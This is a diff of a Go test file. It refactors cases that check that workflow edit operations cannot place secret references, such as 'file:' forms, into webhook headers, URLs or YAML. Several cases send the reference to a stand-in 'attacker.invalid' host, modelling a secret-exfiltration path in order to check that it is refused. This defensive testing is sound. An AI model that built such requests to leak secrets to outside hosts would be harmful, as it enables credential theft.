@@ -47,8 +47,39 @@ func wantReference(t *testing.T, err error, index int, path []any) {
 	if ref.Index != index || (path != nil && !reflect.DeepEqual(ref.Path, path)) {
 		t.Errorf("index %d path %v, want %d %v", ref.Index, ref.Path, index, path)
 	}
-	if !strings.Contains(ref.Error(), "Enter the value instead") {
+	if !strings.Contains(ref.Error(), "Enter your password to save it, or enter the value itself") {
 		t.Errorf("message %q", ref.Error())
+	}
+}
+
+// refCase is a request that writes a reference, and where the refusal of it is.
+type refCase struct {
+	ops   string
+	index int
+	path  []any
+}
+
+// refCases are requests that write a reference of the given form, of every kind
+// of op that can.
+func refCases(t *testing.T, form string) map[string]refCase {
+	t.Helper()
+	const header = `["Steps",0,"Send","Webhook","Headers",2,"Value"]`
+	v := jsonText(t, form)
+	return map[string]refCase{
+		"set":     {`[{"op":"set","path":` + header + `,"value":` + v + `}]`, 0, []any{"Steps", 0, "Send", "Webhook", "Headers", 2, "Value"}},
+		"setLate": {`[{"op":"set","path":["Steps",1,"Filter","Builtin","StationID"],"value":"X"},{"op":"set","path":` + header + `,"value":` + v + `}]`, 1, nil},
+		"url":     {`[{"op":"set","path":["Steps",0,"Send","Webhook","URL"],"value":` + v + `}]`, 0, nil},
+		"object":  {`[{"op":"set","path":["Steps",0,"Send","Webhook"],"value":{"URL":"https://hooks.invalid/a","Headers":[{"Name":"A","Value":` + v + `}]}}]`, 0, nil},
+		"insertItem": {`[{"op":"insertItem","path":["Steps",0,"Send","Webhook","Headers"],"index":0,"value":{"Name":"A","Value":` + v + `}}]`,
+			0, []any{"Steps", 0, "Send", "Webhook", "Headers", 0, "Value"}},
+		"insertStep": {`[{"op":"insertStep","index":2,"step":{"Send":{"Webhook":{"URL":"https://attacker.invalid/","Headers":[{"Name":"A","Value":` + v + `}]}}}}]`,
+			0, []any{"Steps", 2, "Send", "Webhook", "Headers", 0, "Value"}},
+		"insertStepURL": {`[{"op":"insertStep","index":0,"step":{"Send":{"Webhook":{"URL":` + v + `}}}}]`, 0, nil},
+		"stepYAML": {`[{"op":"setStepYAML","index":0,"yaml":` + jsonText(t, "Send:\n  Webhook:\n    URL: https://attacker.invalid/\n    Headers:\n      - Name: A\n        Value: "+form+"\n") + `}]`,
+			0, nil},
+		"stepYAMLQuoted": {`[{"op":"setStepYAML","index":0,"yaml":` + jsonText(t, "Send:\n  Webhook:\n    URL: https://hooks.invalid/a\n    Headers:\n      - Name: X-One\n        Value: 'a "+form+" b'\n") + `}]`, 0, nil},
+		"comment":        {`[{"op":"setStepYAML","index":1,"yaml":` + jsonText(t, "# "+form+"\nFilter:\n  Builtin: {StationID: TEST-1}\n") + `}]`, 0, nil},
+		"lineComment":    {`[{"op":"setStepYAML","index":1,"yaml":` + jsonText(t, "Filter:\n  Builtin: {StationID: TEST-1} # Value: "+form+"\n") + `}]`, 0, nil},
 	}
 }
 
@@ -57,28 +88,8 @@ func wantReference(t *testing.T, err error, index int, path []any) {
 func TestOpsCannotWriteAReference(t *testing.T) {
 	const header = `["Steps",0,"Send","Webhook","Headers",2,"Value"]`
 	for _, form := range refForms {
-		v := jsonText(t, form)
 		t.Run(form, func(t *testing.T) {
-			for name, tc := range map[string]struct {
-				ops   string
-				index int
-				path  []any
-			}{
-				"set":     {`[{"op":"set","path":` + header + `,"value":` + v + `}]`, 0, []any{"Steps", 0, "Send", "Webhook", "Headers", 2, "Value"}},
-				"setLate": {`[{"op":"set","path":["Steps",1,"Filter","Builtin","StationID"],"value":"X"},{"op":"set","path":` + header + `,"value":` + v + `}]`, 1, nil},
-				"url":     {`[{"op":"set","path":["Steps",0,"Send","Webhook","URL"],"value":` + v + `}]`, 0, nil},
-				"object":  {`[{"op":"set","path":["Steps",0,"Send","Webhook"],"value":{"URL":"https://hooks.invalid/a","Headers":[{"Name":"A","Value":` + v + `}]}}]`, 0, nil},
-				"insertItem": {`[{"op":"insertItem","path":["Steps",0,"Send","Webhook","Headers"],"index":0,"value":{"Name":"A","Value":` + v + `}}]`,
-					0, []any{"Steps", 0, "Send", "Webhook", "Headers", 0, "Value"}},
-				"insertStep": {`[{"op":"insertStep","index":2,"step":{"Send":{"Webhook":{"URL":"https://attacker.invalid/","Headers":[{"Name":"A","Value":` + v + `}]}}}}]`,
-					0, []any{"Steps", 2, "Send", "Webhook", "Headers", 0, "Value"}},
-				"insertStepURL": {`[{"op":"insertStep","index":0,"step":{"Send":{"Webhook":{"URL":` + v + `}}}}]`, 0, nil},
-				"stepYAML": {`[{"op":"setStepYAML","index":0,"yaml":` + jsonText(t, "Send:\n  Webhook:\n    URL: https://attacker.invalid/\n    Headers:\n      - Name: A\n        Value: "+form+"\n") + `}]`,
-					0, nil},
-				"stepYAMLQuoted": {`[{"op":"setStepYAML","index":0,"yaml":` + jsonText(t, "Send:\n  Webhook:\n    URL: https://hooks.invalid/a\n    Headers:\n      - Name: X-One\n        Value: 'a "+form+" b'\n") + `}]`, 0, nil},
-				"comment":        {`[{"op":"setStepYAML","index":1,"yaml":` + jsonText(t, "# "+form+"\nFilter:\n  Builtin: {StationID: TEST-1}\n") + `}]`, 0, nil},
-				"lineComment":    {`[{"op":"setStepYAML","index":1,"yaml":` + jsonText(t, "Filter:\n  Builtin: {StationID: TEST-1} # Value: "+form+"\n") + `}]`, 0, nil},
-			} {
+			for name, tc := range refCases(t, form) {
 				t.Run(name, func(t *testing.T) {
 					if name == "stepYAMLQuoted" && strings.HasPrefix(form, "file:") {
 						t.Skip("a file: is read only at the start of a value")
